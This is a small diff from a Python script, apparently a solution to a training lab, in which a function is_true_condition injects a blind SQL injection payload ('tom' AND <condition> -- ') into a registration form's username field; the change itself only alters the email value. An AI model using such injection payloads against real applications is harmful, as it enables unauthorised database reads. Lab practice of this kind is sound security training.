@@ -20,7 +20,7 @@ def is_true_condition(sql_condition: str) -> bool:
     payload = f"tom' AND {sql_condition} -- "
     data = {
         "username_reg": payload,
-        "email_reg": "test@gmail.com",
+        "email_reg": "a@gmail.com",
         "password_reg": "123456",
         "confirm_password_reg": "123456",
     }
